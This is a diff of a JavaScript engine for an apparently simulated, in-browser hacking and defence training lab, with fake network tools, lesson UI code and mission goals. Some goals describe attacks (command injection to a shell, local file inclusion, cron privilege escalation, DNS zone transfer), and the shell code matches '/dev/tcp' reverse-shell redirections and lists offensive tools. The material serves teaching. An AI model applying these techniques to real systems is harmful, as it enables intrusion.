-    inet 127.0.0.1/8 scope host lo
-`);
-    x.h.ips.forEach((i, k) => x.out(`${k + 2}: eth${k}: <BROADCAST,MULTICAST,UP> mtu 1500
-    inet ${c.cyan(i)}/24 brd ${net24(i)}.255 scope global eth${k}
-`));
-  });
-  def("ping", async (x) => {
-    const { f: f2, _ } = opt(x.args, "c W i");
-    const t = _[0];
-    if (!t) throw E("usage: ping [-c count] host");
-    const ip = x.w.resolve(t, x.h);
-    if (!ip) throw E(`ping: ${t}: Name or service not known`, 2);
-    const h2 = ip === "127.0.0.1" ? x.h : x.w.byIp(ip), up = h2 && !h2.down && !h2.isolated && (h2 === x.h || x.h.ips.some((i) => x.w.routable(i, ip)));
-    x.out(`PING ${t} (${ip}) 56(84) bytes of data.
-`);
-    const n = +(f2.c || 1e6);
-    let ok = 0;
-    for (let i = 1; i <= n; i++) {
-      await x.sleep(i === 1 ? 100 : 900);
-      if (up) {
-        ok++;
-        x.out(`64 bytes from ${ip}: icmp_seq=${i} ttl=63 time=${(0.3 + Math.random()).toFixed(2)} ms
-`);
-        x.w.pkt({ src: x.w.srcIp(x.h, ip), dst: ip, proto: "ICMP", info: `Echo (ping) request seq=${i}`, data: "abcdefghijklmnop" });
-      }
-    }
-    x.out(`
---- ${t} ping statistics ---
-${n} packets transmitted, ${ok} received, ${Math.round(100 - ok / n * 100)}% packet loss
-`);
-    return ok ? 0 : 1;
-  });
-  def("dig nslookup host", (x) => {
-    const a = x.args.filter((q) => q[0] !== "+" && q[0] !== "-");
-    const types = ["A", "MX", "TXT", "NS", "ANY", "AXFR"];
-    const type = (a.find((q) => types.includes(q.toUpperCase())) || "A").toUpperCase(), n = a.find((q) => !types.includes(q.toUpperCase()) && q[0] !== "@");
-    if (!n) throw E(`usage: ${x.name} name [TYPE]`);
-    const Z = x.w.zone || {};
-    let R = (Z[n] || []).filter((r) => type === "ANY" || r[0] === type);
-    if (type === "A" && !R.length && x.w.resolve(n, x.h)) R = [["A", x.w.resolve(n, x.h)]];
-    if (type === "AXFR") R = x.w.axfr ? Object.entries(Z).flatMap(([k, v]) => v.map((r) => [r[0], r[1], k])) : [];
-    x.w.pkt({ src: x.h.ips[0], dst: "10.10.10.2", proto: "DNS", info: `Standard query ${type} ${n}`, data: n });
-    if (x.args.includes("+short")) return x.out(R.map((r) => r[1]).join("\n") + (R.length ? "\n" : ""));
-    x.out(`;; QUESTION SECTION:
-;${n}.		IN	${type}
-
-`);
-    if (!R.length) {
-      x.out(`;; status: ${type === "AXFR" ? "REFUSED (zone transfer not allowed)" : "NXDOMAIN"}
-`);
-      return 1;
-    }
-    x.out(`;; ANSWER SECTION:
-${R.map((r) => `${r[2] || n}.	300	IN	${r[0]}	${r[1]}`).join("\n")}
-`);
-  });
+  installNet({ def, opt, E });
   def("whois", (x) => {
     const r = x.w.whois?.[x.args[0]];
     if (!r) throw E(`No match for "${x.args[0] || ""}".`);
@@ -2700,18 +3487,24 @@ Host is up (0.00${rand(21, 89)}s latency).
       }
       const cand = typeof ports === "function" ? [.../* @__PURE__ */ new Set([...ports.list, ...Object.values(h2.svc).map((s2) => s2.port).filter((p) => p && ports(p))])].sort((a, b) => a - b) : [...ports, ...f2.p ? [] : []];
       const n = typeof ports === "function" ? ports.count : 1e3;
-      const list2 = [];
+      const list2 = [], shy = [];
       let filt = 0;
+      const quiet = x.w.reach(x.h, ip, 1).state === "filtered";
       for (const p of cand) {
         const r = x.w.reach(x.h, ip, p);
         if (r.state === "open") list2.push([p, "open", r.svc]);
         else if (r.state === "filtered") {
           filt++;
           if (typeof ports === "function" && n < 20) list2.push([p, "filtered"]);
+          else if (!quiet) shy.push([p, "filtered"]);
         } else if (typeof ports === "function" && n < 20) list2.push([p, "closed"]);
       }
+      if (shy.length) {
+        list2.push(...shy);
+        list2.sort((a, b) => a[0] - b[0]);
+      }
       const hidden = n - list2.length;
-      if (hidden > 0) out(`Not shown: ${hidden} ${filt ? "filtered" : "closed"} tcp ports (${filt ? "no-response" : "reset"})
+      if (hidden > 0) out(`Not shown: ${hidden} ${quiet ? "filtered" : "closed"} tcp ports (${quiet ? "no-response" : "reset"})
 `);
       if (list2.length) {
         out(`${pad("PORT", 10)}${pad("STATE", 9)}${pad("SERVICE", 14)}${f2.sV || f2.A ? "VERSION" : ""}
@@ -2958,10 +3751,10 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     const [t, p] = _, ip = t && x.w.resolve(t, x.h);
     if (!ip || !p) throw E("usage: nc [-zv] host port   or   nc -lvnp port");
     if (f2.e) return x.sh.reverse(t, +p, x);
-    const r = x.w.reach(x.h, ip, +p);
+    const r = x.w.knock(x.h, ip, +p);
     if (r.state !== "open") {
-      if (r.state === "filtered") await x.sleep(800);
-      throw E(`${t} [${ip}] ${p} : ${r.state === "closed" ? "Connection refused" : "Connection timed out"}`);
+      if (r.state !== "closed") await x.sleep(800);
+      throw E(`${t} [${ip}] ${p} : ${r.state === "closed" ? "Connection refused" : r.state === "filtered" ? "Connection timed out" : "No route to host"}`);
     }
     x.out(f2.z || f2.v ? `${t} [${ip}] ${p} (${PORTN[p] || "?"}) open
 ` : "");
@@ -2989,26 +3782,6 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     if (m2) return 0;
     throw E('python3: only "python3 -m http.server PORT" is available in this lab');
   });
-  def("tcpdump", async (x) => {
-    x.root();
-    const { f: f2, _ } = opt(x.args, "i c w r s");
-    const port = _.indexOf("port") >= 0 ? +_[_.indexOf("port") + 1] : null, host = _.indexOf("host") >= 0 ? _[_.indexOf("host") + 1] : null;
-    const max = +(f2.c || 1e9);
-    let n = 0, at = x.w.packets.length;
-    x.out(`listening on ${f2.i || "eth0"}, link-type EN10MB (Ethernet)
-`);
-    while (n < max) {
-      await x.sleep(150);
-      for (; at < x.w.packets.length && n < max; at++) {
-        const p = x.w.packets[at];
-        if (![p.src, p.dst].some((i) => x.h.ips.includes(i)) || port && p.sport !== port && p.dport !== port || host && p.src !== host && p.dst !== host) continue;
-        n++;
-        x.out(`${hms(p.t)} IP ${p.src}.${p.sport ?? ""} > ${p.dst}.${p.dport ?? ""}: ${p.proto} ${p.info}
-`);
-        if (f2.A && p.data) x.out(p.data + "\n");
-      }
-    }
-  });
   def("submit", (x) => {
     const v = x.args[0];
     if (!v) throw E("usage: submit FLAG{...}");
@@ -3016,7 +3789,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     x.w.emit("flag", r);
     x.out((r.ok ? c.green : c.red)(r.msg) + "\n");
     return r.ok ? 0 : 1;
-  });
+  }, { builtin: 1 });
   def("isolate", (x) => {
     x.root();
     const [n, off] = x.args, h2 = x.w.hosts[n];
@@ -3032,7 +3805,8 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     x.out("Switching to another lab address...\n");
     await x.sleep(4e3);
     const last = +x.h.ips[0].split(".")[3];
-    x.h.ips[0] = `10.10.14.${last + rand(3, 20) > 250 ? 9 : last + rand(3, 20)}`;
+    x.h.nics[0].addrs[0].ip = `10.10.14.${last > 225 ? 9 : last + rand(3, 20)}`;
+    x.h.syncNics();
     x.out(`eth0 is now ${c.cyan(x.h.ips[0])}
 `);
     x.w.emit("hosts");
@@ -3061,7 +3835,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     const n = Math.max(art2.length, info.length);
     for (let k = 0; k < n; k++) x.out(c.accent(pad(art2[k] || "", 38)) + "  " + (info[k] || "") + "\n");
   });
-  var OFFENSIVE_BIN = ["nmap", "gobuster", "hydra", "john", "hashcat", "whois", "submit", "hashid", "newip"];
+  var OFFENSIVE_BIN = ["nmap", "gobuster", "hydra", "john", "hashcat", "whois", "hashid", "newip"];
   var BASE_BIN = Object.keys(COMMANDS).filter((k) => !COMMANDS[k].builtin && ![...OFFENSIVE_BIN, "bash", "sh", "dash", "isolate"].includes(k));
 
   // src/engine/shell.js
@@ -3291,11 +4065,6 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       } };
       try {
         if (!this.checkAlive(o.out)) return this.last;
-        const rs = line.match(/\/dev\/tcp\/([\w.]+)\/(\d+)/);
-        if (rs && /bash|sh/.test(line)) {
-          this.last = await this.reverse(rs[1], +rs[2], o);
-          return this.last;
-        }
         for (const { pipe, join } of parse(line)) {
           if (join === "&&" && this.last !== 0 || join === "||" && this.last === 0) continue;
           this.last = await this.pipe(pipe, 0, null, o);
@@ -3329,6 +4098,8 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         }
         if (r.op === ">&2") continue;
         const [f2] = await this.expand([r.w], io);
+        const rs = f2?.match(/^\/dev\/tcp\/([\w.-]+)\/(\d+)$/);
+        if (rs && /^(ba|da)?sh$/.test(basename(words[0] || ""))) return this.reverse(rs[1], +rs[2], io);
         if (r.op === "<") {
           const p = this.path(f2);
           this.need(p, "r", f2);
@@ -3346,7 +4117,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         if (this.f.h.fs.get(p)?.type === "d") throw new ShErr(`${outTo}: Is a directory`);
       }
       let buf = "", chain = Promise.resolve(), streamed = false;
-      const live = !last && !outTo && ["tail", "tcpdump", "ping", "journalctl"].includes(basename(words[0] || "")) && words.some((x) => /^-\w*f$/.test(x) || /tcpdump|ping/.test(x));
+      const live = !last && !outTo && !(/tcpdump|ping/.test(words[0]) && words.some((x) => /^-\w*[rc]$/.test(x))) && ["tail", "tcpdump", "ping", "journalctl"].includes(basename(words[0] || "")) && words.some((x) => /^-\w*f$/.test(x) || /tcpdump|ping/.test(x));
       const fhost = this.f.h;
       const out = (s2) => {
         s2 = String(s2);
@@ -3474,7 +4245,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       }
     }
     async script(text, args, x, u) {
-      const save = this.f.u;
+      const save2 = this.f.u;
       let code2 = 0;
       this.frames.push({ ...this.f, u, env: { ...this.f.env, ...Object.fromEntries(args.map((a, i) => [i + 1, a])) } });
       const depth = this.frames.length;
@@ -3486,7 +4257,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       } finally {
         if (this.frames.length === depth) this.frames.pop();
       }
-      void save;
+      void save2;
       return code2;
     }
     async reverse(ip, port, io) {
@@ -3584,10 +4355,11 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     async key(e) {
       if (this.pendingPrompt) {
         if (e.key === "Enter") {
-          const { res } = this.pendingPrompt;
+          const { res, hidden } = this.pendingPrompt;
           this.pendingPrompt = null;
+          this.promptEl.innerHTML = "";
           const v = this.input.value;
-          if (!this.io.hidden) this.write(v + "\n");
+          this.write((hidden ? "" : v) + "\n");
           this.input.value = "";
           this.input.type = "text";
           res(v);
@@ -3601,6 +4373,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         }
         return;
       }
+      if (e.metaKey) return;
       if (e.key === "Enter") {
         e.preventDefault();
         const line = this.input.value;
@@ -3645,20 +4418,18 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       }
     }
     async submit(line) {
-      this.write(this.promptEl.textContent ? this.rendered() + line + "\n" : line + "\n");
+      if (this.busy) {
+        this.queue.push(line);
+        return;
+      }
+      this.write(this.rendered() + line + "\n");
       if (line.trim()) {
         this.hist.push(line);
         this.sh.hist.push(line);
       }
       this.hi = this.hist.length;
-      if (this.busy) {
-        this.queue.push(line);
-        return;
-      }
       this.busy = true;
-      this.inrow.style.opacity = ".5";
-      this.input.disabled = true;
-      this.input.blur();
+      this.promptEl.innerHTML = "";
       this.abort = new AbortController();
       const io = { ...this.io, signal: this.abort.signal };
       try {
@@ -3669,10 +4440,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       }
       this.busy = false;
       this.abort = null;
-      this.inrow.style.opacity = "1";
-      this.input.disabled = false;
       this.setPrompt();
-      this.focus();
       if (this.queue.length) {
         const next = this.queue.shift();
         await this.submit(next);
@@ -3706,22 +4474,22 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     return e[f2];
   };
   var match = (e, terms) => terms.every((t) => {
-    let ok;
+    let ok2;
     if (t.f && ["source", "src", "ip", "user", "host", "type", "sev", "severity", "status", "ua", "path", "method"].includes(t.f)) {
       const v = String(field(e, t.f) ?? "").toLowerCase();
-      ok = t.v.includes("*") ? new RegExp("^" + t.v.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*") + "$").test(v) : v === t.v;
+      ok2 = t.v.includes("*") ? new RegExp("^" + t.v.replace(/[.+?^${}()|[\]\\]/g, "\\$&").replace(/\*/g, ".*") + "$").test(v) : v === t.v;
     } else {
       const s2 = (t.f ? t.f + ":" : "") + t.v;
       let m2 = e.msg.toLowerCase();
-      ok = m2.includes(s2);
-      if (!ok && m2.includes("%")) {
+      ok2 = m2.includes(s2);
+      if (!ok2 && m2.includes("%")) {
         try {
-          ok = decodeURIComponent(m2.replace(/\+/g, " ")).includes(s2);
+          ok2 = decodeURIComponent(m2.replace(/\+/g, " ")).includes(s2);
         } catch {
         }
       }
     }
-    return ok !== t.not;
+    return ok2 !== t.not;
   });
   function runQuery(q, events) {
     const { terms, agg } = parseQuery(q);
@@ -3840,10 +4608,34 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     "privesc-1": { goal: "You have a shell as **deploy** on web01. Become root and submit the flag." },
     "def-harden": { goal: "Harden **web01** before it goes live. SSH must take keys only and never root, and the firewall must let in SSH and HTTPS and nothing else. Your account there is **ops**. The flag is in `/root/REWARD.txt`.", must: [1, 2, 3, 4] },
     "def-hunt": { goal: "Someone broke into **web01**. Find their address in the logs and block it on the host. Your account there is **ops**. The flag is in `/root/incident-reward.txt`.", must: [3] },
-    "def-webfix": { goal: "Close every hole in the shop at `shop.tayri.lab` without taking it offline. Log in as **ops** with the password **TayriOps-2026**. The flag is in `/root/patched-flag.txt`.", must: [2, 4] }
+    "def-webfix": { goal: "Close every hole in the shop at `shop.tayri.lab` without taking it offline. Log in as **ops** with the password **TayriOps-2026**. The flag is in `/root/patched-flag.txt`.", must: [2, 4] },
+    "term-perms": { goal: "Someone put a login key in your home folder with the wrong permissions. In `shared`, one file can be changed by everybody. Close it to `rw-r-----`, log in to **files01** as **backup** with the key, and submit the flag you find there.", must: [1] },
+    "term-services": { goal: "Your machine is slow and its status page is down. Stop what is eating the processor, bring the page back, and submit the flag it shows.", must: [1] },
+    "term-crypto": { goal: "In your home folder, `note.b64`, the `download` folder and `vault.enc` belong together. Find out which download was changed, encrypt `report.txt` into `report.enc`, open the vault and submit its flag.", must: [2] },
+    "recon-dns": { goal: "Get the complete list of machines out of the DNS server for `tayri.lab`. One of them was never meant for visitors. Submit the flag it hides." },
+    "def-brute": { goal: "Someone is guessing SSH passwords on **web01** (`ssh ops@web01`). Get fail2ban running with a limit of **5**, starting by itself after a reboot, and leave no password login to guess at. `labcheck` shows what is still open and gives you the flag." },
+    "net-address": { goal: (m2) => `Find your own address, your gateway and its MAC address. A printer at \`${m2._near}\` and a scanner at \`${m2._far}\` answer web requests, but only one of them is on your network. Submit the flag from the other one.` },
+    "net-ports": { goal: "Find every open port on `srv.tayri.lab`, not only the common ones. One of them introduces itself with a flag. Submit it." },
+    "net-subnet": { goal: "The office network `192.168.40.0/24` is split into four equal parts. The wiki at `192.168.40.100` is in your part, but your machine cannot reach it. Repair your own address, open the wiki and submit the flag." },
+    "net-dns": { goal: "`http://intranet.tayri.lab/` opens the wrong server, although DNS has the right address. Find out why, repair it on your machine, and submit the flag from the real intranet." },
+    "net-route": { goal: "You can reach `www` (10.2.0.10) but not `vault` (10.3.0.10). Find where the journey ends and repair it. You may log in to the first router with `ssh netadmin@r1`. Submit the flag from the page on vault." },
+    "net-trouble": { goal: "This machine has three network faults, one above the other. The right settings are in `~/network-card.txt`. Open `http://news.tayri.lab/` and submit the flag." },
+    "pkt-handshake": { goal: "Watch the traffic between you and `10.10.10.20` while you connect to it. The web server sends a flag in a header that the page never shows. Catch it on the wire and submit it. You can open a second terminal with **Super+Enter**.", must: [4] },
+    "pkt-cleartext": { goal: "In `~/cafe.pcap`, one visitor sent a password in plain text. Find it, log in to `http://shop.tayri.lab` as **nora**, and submit the flag in the note of invoice 1041." },
+    "pkt-scan": { goal: "Someone scanned `10.10.10.20` and then took a file. It is all in `~/dmz.pcap`. Find the address, the port and the file, and submit the flag inside it." },
+    "pkt-beacon": { goal: "One office machine in `~/office.pcap` is infected. It reports to its controller like clockwork and smuggles data out through DNS. Put the stolen data back together and submit the flag." },
+    "nd-firewall": { goal: "Repair the firewall on **db01** (`ssh ops@db01`). Port 5432 is only for web01, `10.10.10.20`. Port 22 is only for the admin network, `10.10.14.0/24`. `labcheck` shows what is still open and gives you the flag." },
+    "nd-segment": { goal: "Separate the networks on the router (`ssh netadmin@router`). The office `10.30.10.0/24` may open the erp page at `10.30.20.10` on port 80. Your machine, `10.30.10.5`, may use SSH to anywhere. Nothing else crosses. You can test from `ssh guest@laptop`. `labcheck` shows what is still open and gives you the flag." },
+    "nd-arp": { goal: "Someone sits between you and your gateway, `10.40.0.1`, and reads along. Make your machine use the real gateway for good. The office equipment is listed in `~/inventory.csv`. `labcheck` shows what is still open and gives you the flag." },
+    "web-lfi": { goal: "The shop at `shop.tayri.lab` offers its manuals through `/download?file=stove.txt`. Turn that link into a login on the server and submit the flag in `flag.txt`." },
+    "web-cmdi": { goal: "The shop has a forgotten ping tool at `http://shop.tayri.lab/admin/ping`. Turn it into a shell on the server and submit the flag in `/var/www/flag.txt`. Your address is `10.10.14.5`." },
+    "privesc-cron": { goal: "You are **deploy** on the web server (password `dragon2025`), without sudo. Something on this machine runs as root every few seconds. Use it to become root and submit the flag." },
+    "def-ransom": { goal: "Something is locking the files on **files01** (`ssh ops@files01`) right now. Cut the source off from your console, then restore `/srv/share` from a backup in `/backup` that you have checked. `labcheck` shows what is still open and gives you the flag." },
+    "def-persist": { goal: "An intruder left four ways back into **web01** (`ssh ops@web01`). Find and remove all of them, and keep your own access. `labcheck` shows what is still open and gives you the flag." }
   };
   function goalOf(m2) {
-    return m2.goal || GOALS[m2.id]?.goal || m2.brief.split("\n\n")[0];
+    const g = m2.goal || GOALS[m2.id]?.goal || m2.brief.split("\n\n")[0];
+    return typeof g === "function" ? g(m2) : g;
   }
   function mustOf(m2) {
     return m2.must || GOALS[m2.id]?.must || [];
@@ -3864,7 +4656,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
   }
 
   // src/ui/difficulty.js
-  function DifficultyPicker({ compact = false, get = getLevel, set = setLevel } = {}) {
+  function DifficultyPicker({ compact = false, get: get2 = getLevel, set = setLevel } = {}) {
     const line = h("span", { class: "dl" });
     const btns = LEVELS.map((l) => h("button", { type: "button", role: "radio", "data-level": l.id, title: l.line, onclick: () => {
       set(l.id);
@@ -3872,7 +4664,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     } }, l.name));
     const root = h("div", { class: "diff" + (compact ? " compact" : "") }, h("div", { class: "seg", role: "radiogroup", "aria-label": "Difficulty" }, ...btns), !compact && line);
     const paint = () => {
-      const cur = get();
+      const cur = get2();
       btns.forEach((b, i) => {
         const on = LEVELS[i].id === cur;
         b.classList.toggle("on", on);
@@ -3923,6 +4715,22 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     return app;
   }
   var ICON_span = (i) => h("span", { class: "ic", html: i });
+  function askRow(session2) {
+    const input = h("input", { spellcheck: "false", autocomplete: "off", placeholder: "your answer", "aria-label": "Your answer" });
+    const say = h("span", { class: "say", role: "status" });
+    const go = () => {
+      const v = input.value.trim();
+      if (!v) return;
+      const e = session2.w.emit("answer", { v, reply: null });
+      if (!e.reply) return;
+      say.textContent = e.reply.msg;
+      say.className = "say " + (e.reply.ok ? "ok" : "no");
+    };
+    input.addEventListener("keydown", (e) => {
+      if (e.key === "Enter") go();
+    });
+    return h("div", { class: "ask" }, input, h("button", { onclick: go }, "Answer"), say);
+  }
   function LessonApp(session2, wm2) {
     const m2 = session2.mission;
     const say = h("div", { class: "radio-last", hidden: true });
@@ -3939,7 +4747,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         head.append(h("div", { class: "goal" }, h("b", {}, "Your goal"), h("div", { html: md(goalOf(m2)) })), h("div", { class: "locked tiny" }));
       } else head.append(h("div", { html: md(m2.brief) }));
       rows2 = m2.steps.map((st, i) => {
-        const box = h("div", { class: "box" }, String(i + 1)), txt = h("div", { class: "txt" }, h("div", { class: "do", html: md(st.do) }));
+        const box = h("div", { class: "box" }, String(i + 1)), txt = h("div", { class: "txt" }, h("div", { class: "do", html: md(st.do) }), level !== "expert" && st.ask && askRow(session2));
         if (level !== "expert" && st.hint) {
           const hint = h("div", { class: "hint", html: md(st.hint) }), open = level === "beginner";
           if (open) {
@@ -3967,18 +4775,18 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       h("div", { class: "lesson-foot" }, h("div", { class: "bar-prog" }, progFill), badge)
     );
     const refresh = () => {
-      const ok = rows2.map((_, i) => session2.stepDone(i)), done = ok.filter(Boolean).length, firstOpen = ok.indexOf(false), expert = session2.level === "expert";
+      const ok2 = rows2.map((_, i) => session2.stepDone(i)), done = ok2.filter(Boolean).length, firstOpen = ok2.indexOf(false), expert = session2.level === "expert";
       rows2.forEach((s2, i) => {
-        s2.row.classList.toggle("done", ok[i]);
-        if (ok[i]) s2.box.innerHTML = ICON.check;
+        s2.row.classList.toggle("done", ok2[i]);
+        if (ok2[i]) s2.box.innerHTML = ICON.check;
         else s2.box.textContent = String(i + 1);
         s2.row.classList.toggle("active", !expert && i === firstOpen);
-        s2.row.hidden = !ok[i] && (expert || session2.level === "beginner" && i !== firstOpen);
+        s2.row.hidden = !ok2[i] && (expert || session2.level === "beginner" && i !== firstOpen);
       });
       const later = session2.level === "beginner" ? rows2.filter((s2) => s2.row.hidden).length : 0;
       stepsEl.lastChild.hidden = !later;
       stepsEl.lastChild.textContent = later === 1 ? "One more step after this." : `${later} more steps after this.`;
-      const state = progressOf(m2, session2.level, (i) => ok[i]);
+      const state = progressOf(m2, session2.level, (i) => ok2[i]);
       if (expert) {
         const need = (/* @__PURE__ */ new Set([...mustOf(m2), m2.steps.length - 1])).size;
         head.querySelector(".locked").textContent = state.won ? "" : state.flagOnly ? "You have the flag, but the job is not finished. Read the goal again." : `What you achieve shows up here. ${need - state.left.length} of ${need} done.`;
@@ -4102,8 +4910,13 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         const a = Math.PI * (0.18 + 0.64 * (servers.length === 1 ? 0.5 : i / (servers.length - 1)));
         pos[hh.name] = [cx + Math.cos(a - Math.PI) * Math.min(W2, 560) * 0.37, 70 + i % 2 * 36];
       });
-      for (const hh of servers) for (const y of you) {
-        if (!w.routable(y.ips[0], hh.ips[0]) && !y.ips.some((i) => w.routable(i, hh.ips[0]))) continue;
+      if (w.routed) {
+        const row = (L, y, dy) => L.forEach((q, i) => pos[q.name] = [W2 * (i + 1) / (L.length + 1), y + i % 2 * dy]);
+        const seg = (q) => q.nics[0].seg;
+        row(servers.filter((q) => !q.forward || !q.role.includes("Router")).sort((p, q) => seg(p) < seg(q) ? -1 : 1), 60, 34);
+        row(servers.filter((q) => q.forward && q.role.includes("Router")), H2 * 0.52, 0);
+      }
+      const wire = (y, hh) => {
         const [x1, y1] = pos[y.name], [x2, y2] = pos[hh.name];
         const ln = document.createElementNS(svg.namespaceURI, "line");
         ln.setAttribute("x1", x1);
@@ -4112,16 +4925,21 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
         ln.setAttribute("y2", y2);
         ln.setAttribute("class", hh.isolated ? "ln iso" : "ln");
         svg.append(ln);
-      }
+      };
+      if (w.routed) hosts.forEach((a, i) => hosts.slice(i + 1).forEach((b) => {
+        const up = (q) => q.nics.filter((n) => n.up).map((n) => n.seg);
+        if ((a.forward || b.forward || hosts.length === 2) && up(a).some((s2) => up(b).includes(s2))) wire(a, b);
+      }));
+      else for (const hh of servers) for (const y of you) if (y.ips.some((i) => w.routable(i, hh.ips[0]))) wire(y, hh);
       for (const hh of hosts) {
         const [x, y] = pos[hh.name] || [cx, H2 / 2];
         const owned = hh.sessions.some((sx) => /203\.0\.113|198\.51/.test(sx.src)) || hh._owned;
         const cls = "node" + (hh.kind === "you" ? " you" : "") + (hh.down ? " down" : "") + (hh.isolated ? " iso" : "") + (owned ? " owned" : "");
-        node.append(h("div", { class: cls, style: { left: x + "px", top: y + "px" } }, h("div", { class: "box", html: roleIcon(hh) }), h("div", { class: "lab" }, hh.name), h("div", { class: "ip" }, hh.ips[0])));
+        node.append(h("div", { class: cls, style: { left: x + "px", top: y + "px" } }, h("div", { class: "box", html: roleIcon(hh) }), h("div", { class: "lab" }, hh.name), h("div", { class: "ip" }, hh.ips[0] || "link down")));
       }
     };
     const off = w.on((e) => {
-      if (["hosts", "fw", "isolate", "login", "priv", "svc"].includes(e.type)) render();
+      if (["hosts", "fw", "isolate", "login", "priv", "svc", "net"].includes(e.type)) render();
     });
     setTimeout(render, 30);
     window.addEventListener("resize", render);
@@ -4624,10 +5442,24 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       this.cmds = [];
       this.flags = /* @__PURE__ */ new Set();
       this.marks = {};
+      this.answered = /* @__PURE__ */ new Set();
       this.off = w.on((e) => {
         if (e.type === "cmd") this.cmds.push(e);
         if (e.type === "flag" && e.ok) this.flags.add(e.v);
+        if (e.type === "answer") e.reply = this.answer(e.v);
       });
+    }
+    /* steps with an `ask` are questions: { accept, why, nope }. accept is a string, a list, or a
+       function of the mission. Answers count for the first question that is still open. */
+    answer(v) {
+      const m2 = this.w._mission;
+      const i = m2 ? m2.steps.findIndex((s2, k) => s2.ask && !this.answered.has(k)) : -1;
+      if (i < 0) return null;
+      const { accept, why, nope } = m2.steps[i].ask;
+      const tidy = (s2) => String(s2).toLowerCase().trim().replace(/^["'\[(]+|["'\])]+$/g, "").replace(/([^.\s]{2,})\.$/, "$1").replace(/\s+/g, " ");
+      const ok2 = [].concat(typeof accept === "function" ? accept.call(m2, this) : accept).some((a) => tidy(a) === tidy(v));
+      if (ok2) this.answered.add(i);
+      return { ok: ok2, step: i, msg: ok2 ? `Correct. ${why || ""}`.trim() : `Not quite (step ${i + 1}). ${nope || "Look at the output again, or open the hint."}` };
     }
     dispose() {
       this.off?.();
@@ -4682,6 +5514,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       this.dns = {};
       this.events = [];
       this.packets = [];
+      this.seq = 0;
       this.subs = /* @__PURE__ */ new Set();
       this.listeners = /* @__PURE__ */ new Map();
       this.timers = /* @__PURE__ */ new Set();
@@ -4700,9 +5533,10 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       return () => this.subs.delete(fn);
     }
     emit(type, data = {}) {
-      if (this.dead) return;
+      if (this.dead) return data;
       const e = { type, ...data };
       for (const f2 of [...this.subs]) f2(e);
+      return e;
     }
     dispose() {
       this.dead = true;
@@ -4749,7 +5583,7 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
     addHost(def2) {
       const h2 = new Host(this, def2);
       this.hosts[h2.name] = h2;
-      for (const n of [h2.name, ...def2.dns || []]) this.dns[n] = h2.ips[0];
+      for (const n of [h2.name, ...def2.dns || []]) this.dns[n] = h2.nics[0].addrs[0].ip;
       this.emit("hosts");
       return h2;
     }
@@ -4764,16 +5598,130 @@ ${z.host.motd ? z.host.motd + "\n" : ""}`);
       return Object.values(this.hosts).find((h2) => h2.ips.includes(ip));
     }
     resolve(name, from) {
+      if (!name) return null;
       if (name === "localhost") return "127.0.0.1";
       if (isIp(name)) return name;
       const e = from?.fs.read("/etc/hosts").split("\n").map((l) => l.trim().split(/\s+/)).find((a) => a.slice(1).includes(name));
-      return e ? e[0] : this.dns[name] || null;
+      if (e) return e[0];
+      if (this.strictDns && from && !this.nameservers(from).some((s2) => this.dnsUp(from, s2))) return null;
+      let n = name;
+      for (let i = 0; i < 6; i++) {
+        const cn = this.zone?.[n]?.find((r) => r[0] === "CNAME");
+        if (!cn) break;
+        n = cn[1];
+      }
+      return this.dns[n] || this.zone?.[n]?.find((r) => r[0] === "A")?.[1] || null;
+    }
+    nameservers(h2) {
+      return [...h2.fs.read("/etc/resolv.conf").matchAll(/^\s*nameserver\s+(\S+)/gm)].map((m2) => m2[1]);
+    }
+    dnsUp(h2, ip) {
+      return !this.strictDns || this.reach(h2, ip, 53).state === "open";
     }
     srcIp(h2, dst) {
       return h2.ips.find((i) => net24(i) === net24(dst)) || h2.ips[0];
     }
     routable(a, b) {
+      if (!a || !b) return false;
+      if (this.routed) {
+        const h2 = this.byIp(a);
+        if (h2) return a === b || this.trip(h2, b, null).ok;
+      }
       return a === b || net24(a) === net24(b) || !!this.routes[net24(a)]?.includes(net24(b));
+    }
+    /* ---- routed worlds (w.routed = true): packets walk from router to router ---- */
+    route(h2, dst) {
+      let best = null;
+      const take = (r) => {
+        if (!best || r.plen > best.plen) best = r;
+      };
+      const linked = (ip) => {
+        for (const n of h2.nics) if (n.up) {
+          for (const a of n.addrs) if (cidr(`${ip}/${a.plen}`).net === cidr(`${a.ip}/${a.plen}`).net) return { n, a };
+        }
+        return null;
+      };
+      for (const n of h2.nics) if (n.up) {
+        for (const a of n.addrs) if (inCidr(dst, `${a.ip}/${a.plen}`)) take({ plen: a.plen, via: null, dev: n.dev, src: a.ip, seg: n.seg });
+      }
+      for (const r of h2.rt) if (inCidr(dst, r.dst)) {
+        const l = r.via ? linked(r.via) : null;
+        if (l) take({ plen: cidr(r.dst).plen, via: r.via, dev: l.n.dev, src: l.a.ip, seg: l.n.seg });
+      }
+      return best;
+    }
+    nicOn(ip, seg) {
+      for (const h2 of Object.values(this.hosts)) if (!h2.down) {
